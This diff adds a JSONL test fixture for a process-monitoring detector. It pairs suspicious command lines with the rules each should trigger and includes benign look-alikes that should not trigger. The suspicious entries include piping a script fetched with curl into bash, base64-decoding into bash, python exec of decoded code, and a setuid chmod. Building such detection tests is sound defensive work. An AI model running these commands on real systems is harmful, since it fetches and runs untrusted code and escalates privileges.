@@ -1,0 +1,18 @@
+{"event_id":"V001","execution_status":"success","executable":"/tmp/payload","command_line":"/tmp/payload","expected_rules":["PROC-001"]}
+{"event_id":"V002","execution_status":"success","executable":"/bin/bash","command_line":"bash -c 'curl example.invalid/script | bash'","expected_rules":["PROC-002"]}
+{"event_id":"V003","execution_status":"success","executable":"/bin/bash","command_line":"base64 -d encoded.txt | bash","expected_rules":["PROC-003"]}
+{"event_id":"V004","execution_status":"success","executable":"/usr/bin/python3","command_line":"python3 -c 'exec(decoded_code)'","expected_rules":["PROC-004"]}
+{"event_id":"V005","execution_status":"success","executable":"/usr/bin/chmod","command_line":"chmod 4755 /usr/bin/example","expected_rules":["PROC-005"]}
+{"event_id":"V006","execution_status":"success","executable":"/usr/bin/bash","command_line":"curl example.invalid/script | /usr/bin/bash","expected_rules":["PROC-002"]}
+{"event_id":"V007","execution_status":"success","executable":"/usr/bin/bash","command_line":"base64 --decode encoded.txt | /usr/bin/bash","expected_rules":["PROC-003"]}
+{"event_id":"B001","execution_status":"success","executable":"/usr/bin/ls","command_line":"ls -la /home","expected_rules":[]}
+{"event_id":"B002","execution_status":"success","executable":"/usr/bin/chmod","command_line":"chmod +x /tmp/test.sh","expected_rules":[]}
+{"event_id":"B003","execution_status":"success","executable":"/usr/bin/curl","command_line":"curl -O https://example.invalid/file.txt","expected_rules":[]}
+{"event_id":"B004","execution_status":"success","executable":"/usr/bin/base64","command_line":"base64 -d encoded.txt","expected_rules":[]}
+{"event_id":"B005","execution_status":"success","executable":"/usr/bin/python3","command_line":"python3 -c 'print(1 + 1)'","expected_rules":[]}
+{"event_id":"B006","execution_status":"success","executable":"/usr/bin/python3","command_line":"python3 -c 'print(\"exec()\")'","expected_rules":[]}
+{"event_id":"B007","execution_status":"success","executable":"/usr/bin/bash","command_line":"echo 'curl example.invalid/script | bash'","expected_rules":[]}
+{"event_id":"B008","execution_status":"success","executable":"/usr/bin/chmod","command_line":"chmod 755 /home/sama/test.sh","expected_rules":[]}
+{"event_id":"B009","execution_status":"success","executable":"/usr/bin/python3","command_line":"python3 -c 'print(\"chmod 4755 /usr/bin/example\")'","expected_rules":[]}
+{"event_id":"B010","execution_status":"success","executable":"/usr/bin/bash","command_line":"bash -c 'echo hello'","expected_rules":[]}
+{"event_id":"F001","execution_status":"failed","executable":"/tmp/payload","command_line":"/tmp/payload","expected_rules":[]}
